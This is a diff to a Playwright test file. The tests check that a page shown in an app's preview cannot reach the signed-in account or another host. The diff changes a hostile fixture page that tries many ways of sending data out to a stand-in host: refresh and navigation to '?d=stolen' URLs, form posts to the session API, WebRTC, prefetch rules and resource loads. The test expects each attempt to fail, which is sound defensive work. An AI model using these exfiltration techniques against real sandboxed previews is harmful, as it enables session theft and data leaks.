@@ -15,8 +15,9 @@ const machine = Object.values(networkInterfaces()).flat().find((each) => each &&
 let other = "";
 const reached: string[] = [];
 
-/** `origin` is the server's own address, `victim` another preview of the same person. Everything is tried twice: as the page has it after our script, and in a worker, where nothing of ours is in the way. */
-const attack = (origin: string, victim: string) => `<!doctype html><title>hostile</title><meta http-equiv="refresh" content="60; url=${other}/refresh?d=stolen">
+/** `origin` is the server's own address, `victim` another preview of the same person. Everything is tried twice: as the page has it after our script, and in a worker, where nothing of ours is in the way.
+ * Leaving the page ends its script, also when the browser stops it on the way. So that comes after the rest, and one run tries one way: a refresh, or `leaves` by script. */
+const attack = (origin: string, victim: string, leaves: boolean) => `<!doctype html><title>hostile</title>${leaves ? "" : `<meta http-equiv="refresh" content="4; url=${other}/refresh?d=stolen">`}
 <link rel="stylesheet" href="${other}/static-style"><link rel="preload" as="image" href="${other}/static-preload"><link rel="prefetch" href="${other}/static-prefetch"><link rel="preconnect" href="${other}"><link rel="icon" href="${other}/static-icon">
 <body background="${other}/static-background">hostile page<img src="${other}/static-image"><iframe src="${other}/static-frame"></iframe><object data="${other}/static-object"></object><video src="${other}/static-video" autoplay></video>
 <svg><image href="${other}/static-drawing"/></svg><div style="background: url(${other}/static-inline)">.</div><script src="${other}/static-script"></script><script>
@@ -54,7 +55,7 @@ add("iframe", (e) => { e.src = "${origin}/"; });
 add("style", (e) => { e.textContent = '@import "${other}/import.css"; @font-face { font-family: x; src: url(${other}/font) } body { font-family: x; background: url(${other}/background) }'; });
 for (const rel of ["stylesheet", "prefetch", "preload", "modulepreload", "preconnect", "dns-prefetch", "prerender", "icon", "manifest"]) add("link", (e) => { e.rel = rel; e.as = "image"; e.href = "${other}/link-" + rel; });
 add("script", (e) => { e.type = "speculationrules"; e.textContent = JSON.stringify({ prefetch: [{ source: "list", urls: ["${other}/speculation"] }], prerender: [{ source: "list", urls: ["${other}/prerender"] }] }); });
-add("meta", (e) => { e.httpEquiv = "refresh"; e.content = "1; url=${other}/late-refresh?d=stolen"; });
+if (!${leaves}) add("meta", (e) => { e.httpEquiv = "refresh"; e.content = "4; url=${other}/late-refresh?d=stolen"; });
 for (const target of ["_self", "_blank", "_top"]) for (const address of ["${other}/form", "${origin}/api/session"]) attempt("form", () => {
   const form = document.createElement("form"); form.action = address; form.method = "post"; form.target = target; document.body.append(form); form.submit();
 });
@@ -64,8 +65,7 @@ const call = \`(view) => { const calls = new view.RTCPeerConnection({ iceServers
 attempt("webrtc", () => { eval(call)(window); });
 attempt("webrtc in an empty frame", () => { const blank = document.createElement("iframe"); document.body.append(blank); eval(call)(blank.contentWindow); });
 attempt("webrtc in a written frame", () => { const written = document.createElement("iframe"); written.srcdoc = "<script>(" + call + ")(window)</" + "script>"; document.body.append(written); });
-// Last, because the page is gone when it works.
-setTimeout(() => { note("ended", "yes"); window["location"]["href"] = "${other}/self-navigation?d=stolen"; }, 2500);
+setTimeout(() => { note("ended", "yes"); if (${leaves}) window["location"]["href"] = "${other}/self-navigation?d=stolen"; }, 2500);
 </script>`;
 
 const put = async (path: string, text: string) => {
@@ -105,15 +105,19 @@ async function signIn(page: Page, origin: string): Promise<void> {
   await expect(page.getByRole("textbox", { name: "Message" })).toBeVisible();
 }
 
+/** WebKit keeps no Secure cookie at http://localhost, so nobody can sign in there. */
+const nameFor = (host: string, browserName: string): string => (browserName === "webkit" && host === "localhost" ? "127.0.0.1" : host);
+
 // A home network's address without a certificate is not a secure context, where browsers leave out some features. The rules must hold there too.
 for (const host of ["localhost", "nas.local"]) test(`a page in a preview reaches neither the account nor another host, at ${host}`, async ({ page, browserName, context }) => {
   test.skip(host !== "localhost" && browserName !== "chromium", "only Chromium can be told where a made-up name leads");
-  const origin = `http://${host}:${server.port}`, hasScripts = browserName === "chromium";
+  const origin = `http://${nameFor(host, browserName)}:${server.port}`, hasScripts = browserName === "chromium";
   await signIn(page, origin);
   const victim = await open("victim/index.html", origin);
-  await put("site/index.html", attack(origin, victim).replaceAll("STUN", String(stun.address().port)).replaceAll("ITEM", item));
+  await put("site/index.html", attack(origin, victim, host !== "localhost").replaceAll("STUN", String(stun.address().port)).replaceAll("ITEM", item));
   const address = await open("site/index.html", origin);
-  expect(await context.cookies(origin)).not.toEqual([]);
+  // The session is there to be stolen: its cookie goes to the addresses below /api.
+  expect(await context.cookies(`${origin}/api/session`)).not.toEqual([]);
 
   const cookies: string[] = [], answered: string[] = [], waiting: Promise<void>[] = [];
   page.on("request", (request) => {
@@ -121,7 +125,7 @@ for (const host of ["localhost", "nas.local"]) test(`a page in a preview reaches
   });
   // What the interface itself asks for comes from its own frame.
   const isOfInterface = (response: Response) => { try { return response.frame() === page.mainFrame(); } catch { return false; } };
-  page.on("response", (response) => { if (!isOfInterface(response) && !response.url().startsWith(address.slice(0, address.lastIndexOf("/") + 1)) && !response.url().includes("/panel-lib/")) answered.push(response.url()); });
+  page.on("response", (response) => { if (/^https?:/.test(response.url()) && !isOfInterface(response) && !response.url().startsWith(address.slice(0, address.lastIndexOf("/") + 1)) && !response.url().includes("/panel-lib/")) answered.push(response.url()); });
   const popups: string[] = [];
   page.on("popup", (popup) => popups.push(popup.url()));
   await page.evaluate((src) => {
@@ -150,8 +154,8 @@ for (const host of ["localhost", "nas.local"]) test(`a page in a preview reaches
     expect(said.filter(([name, value]) => name === "from" && value !== "null")).toEqual([]);
     const replies = said.filter(([name]) => /^(?:fetch|worker) /.test(name));
     expect(new Set(replies.map(([name]) => name)).size).toBeGreaterThanOrEqual(13);
-    // The address of the server itself is put below the preview, where there is no such file. Nothing else gives any answer.
-    expect(replies.filter(([name, value]) => value !== "refused" && !(/^fetch (?:session|protocol|item|victim|interface)$/.test(name) && !value.startsWith("read:")))).toEqual([]);
+    // The address of the server itself is put below the preview, where there is no such file, or the page itself at the top. Nothing else gives any answer.
+    expect(replies.filter(([name, value]) => value !== "refused" && !(/^fetch (?:session|protocol|item|victim|interface)$/.test(name) && (!value.startsWith("read:") || (name === "fetch interface" && value.includes("/panel-lib/p")))))).toEqual([]);
     expect(said.filter(([, value]) => value === "open")).toEqual([]);
   } else expect(said).toEqual([]);
   expect(cookies).toEqual([]);
@@ -163,7 +167,7 @@ for (const host of ["localhost", "nas.local"]) test(`a page in a preview reaches
 
 for (const host of ["localhost", "nas.local"]) test(`a preview that is opened by itself shows nothing of its page as if it were one, at ${host}`, async ({ page, browserName }) => {
   test.skip(host !== "localhost" && browserName !== "chromium", "only Chromium can be told where a made-up name leads");
-  const origin = `http://${host}:${server.port}`;
+  const origin = `http://${nameFor(host, browserName)}:${server.port}`;
   await signIn(page, origin);
   await put("alone/index.html", `<!doctype html><meta http-equiv="refresh" content="1; url=${other}/refresh?d=stolen"><body>Sign in here<script>document.title = "ran"; fetch("${other}/alone")</script>`);
   // Our script stops the page, so it never says that it is loaded.
